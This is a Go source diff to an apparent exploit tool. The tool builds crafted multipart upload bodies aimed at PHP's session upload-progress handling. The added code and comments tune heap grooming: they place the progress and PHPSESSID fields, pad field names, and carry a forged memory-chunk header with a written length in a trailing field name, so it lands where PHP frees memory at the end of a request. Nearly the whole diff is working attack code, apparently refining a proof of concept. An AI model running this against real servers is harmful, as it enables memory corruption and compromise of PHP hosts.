@@ -54,6 +54,12 @@ type config struct {
 	baFirst      bool
 	acount   int
 	forgepos int
+	progPos  int
+	progVal  string
+	sidPos   int
+	namePad  int
+	forgeName bool
+	aProgPos int
 	ncookies int
 	cookielen int
 	gCount   int
@@ -98,7 +104,7 @@ func buildA(c config) string {
 		}
 		parts = append(parts,
 			part{name: "PHPSESSID", data: []byte(c.asid)},
-			part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
+			part{name: "PHP_SESSION_UPLOAD_PROGRESS",	data: []byte(c.progVal)},
 			part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
 			part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
 		)
@@ -108,9 +114,20 @@ func buildA(c config) string {
 	for i := 0; i < c.afields; i++ {
 		parts = append(parts, part{name: fmt.Sprintf("p%04d", i), data: []byte(strings.Repeat("x", c.aval))})
 	}
+	prog := part{name: "PHP_SESSION_UPLOAD_PROGRESS",	data: []byte(c.progVal)}
+	k := c.aProgPos
+	if k < 0 {
+		k = 0
+	}
+	if k > len(parts) {
+		k = len(parts)
+	}
+	head := append([]part{}, parts[:k]...)
+	tail := append([]part{}, parts[k:]...)
+	parts = append(head, prog)
+	parts = append(parts, tail...)
 	parts = append(parts,
 		part{name: "PHPSESSID", data: []byte(c.asid)},
-		part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
 		part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
 		part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
 	)
@@ -126,7 +143,7 @@ func buildB(c config) string {
 		// stage2T group repeated stage2V times, and no forged part at all.
 		parts := []part{
 			{name: "PHPSESSID", data: []byte(c.sid)},
-			{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
+			{name: "PHP_SESSION_UPLOAD_PROGRESS",	data: []byte(c.progVal)},
 		}
 		v := strings.Repeat("x", c.s2v)
 		for i := 0; i < c.s2n; i++ {
@@ -142,7 +159,6 @@ func buildB(c config) string {
 	}
 	parts := []part{
 		{name: "PHPSESSID", data: []byte(c.sid)},
-		{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
 	}
 	forge := []byte(strings.Repeat("A", c.forgeLen79))
 	binary.LittleEndian.PutUint64(forge[c.forgeOff:c.forgeOff+8], c.forgeLen)
@@ -153,21 +169,50 @@ func buildB(c config) string {
 	// -forgepos places the forged block among the fillers instead of at the
 	// end, which moves it relative to the session id allocation.
 	inserted := false
+	fillerParts := make([]part, 0, c.stage1N)
 	for j := 0; j < c.stage1N; j++ {
 		if c.forgepos == j {
-			parts = append(parts, forgePart)
+			fillerParts = append(fillerParts, forgePart)
 			inserted = true
 		}
 		v := fmt.Sprintf("v%04d", j) + strings.Repeat("x", c.flen)
 		if len(v) > c.flen {
 			v = v[:c.flen]
 		}
-		parts = append(parts, part{name: fmt.Sprintf("%d", 1000+j), data: []byte(v)})
+		fillerParts = append(fillerParts, part{name: fmt.Sprintf("%d", 1000+j) + strings.Repeat("n", c.namePad), data: []byte(v)})
 	}
 	if !inserted {
-		parts = append(parts, forgePart)
+		fillerParts = append(fillerParts, forgePart)
 	}
+	if c.forgeName {
+		// PHP frees each bucket's value and then its key, so the key of the
+		// last part is the last chunk released at request end. Carrying the
+		// forged header in a field name puts it on top of that list.
+		fillerParts = append(fillerParts, part{name: string(forge), data: []byte("v")})
+	}
+	// The progress field is what starts the session, so its position in the
+	// body fixes how many allocations happened before the id was allocated.
+	prog := part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte(c.progVal)}
+	lst := insertAt(fillerParts, prog, c.progPos)
+	// The session-id field is the value PHP adopts as the session id string,
+	// so its position sets its distance from the forged block.
+	lst = insertAt(lst, part{name: "PHPSESSID", data: []byte(c.sid)}, c.sidPos)
+	parts = lst
 	return buildMultipart(parts, strings.Repeat("B", 10))
+}
+
+// insertAt returns s with p placed before index k, clamped to the ends.
+func insertAt(s []part, p part, k int) []part {
+	if k < 0 {
+		k = 0
+	}
+	if k > len(s) {
+		k = len(s)
+	}
+	out := make([]part, 0, len(s)+1)
+	out = append(out, s[:k]...)
+	out = append(out, p)
+	return append(out, s[k:]...)
 }
 
 // kaPair sends A and then c.bcount B's over one connection, which pins them
@@ -374,6 +419,12 @@ func main() {
 	flag.IntVar(&c.s2fields, "s2fields", 1001, "stage 2 A field count")
 	flag.IntVar(&c.s2aval, "s2aval", 39, "stage 2 A field value length")
 	flag.IntVar(&c.forgepos, "forgepos", -1, "insert the forged part before filler k instead of last")
+	flag.IntVar(&c.progPos, "progpos", 0, "B: insert the session-progress field before filler k (0 = first, as the PoC does)")
+	flag.StringVar(&c.progVal, "progval", "pwn", "value of the PHP_SESSION_UPLOAD_PROGRESS field in A and B")
+	flag.IntVar(&c.sidPos, "sidpos", 0, "B: place the PHPSESSID field before filler k (0 = first, as the PoC does)")
+	flag.IntVar(&c.namePad, "namepad", 0, "B: append this many padding characters to every filler field name")
+	flag.BoolVar(&c.forgeName, "forgename", false, "B: also carry the forged block in a trailing field name")
+	flag.IntVar(&c.aProgPos, "aprogpos", 1<<30, "A: insert the session-progress field before filler k (default = after all fillers, as the PoC does)")
 	emit := flag.String("emit", "", "write the A and B bodies to <prefix>.A and <prefix>.B and exit")
 	ka := flag.Bool("ka", false, "send A and B on one connection (same worker behind round-robin)")
 	flag.Parse()
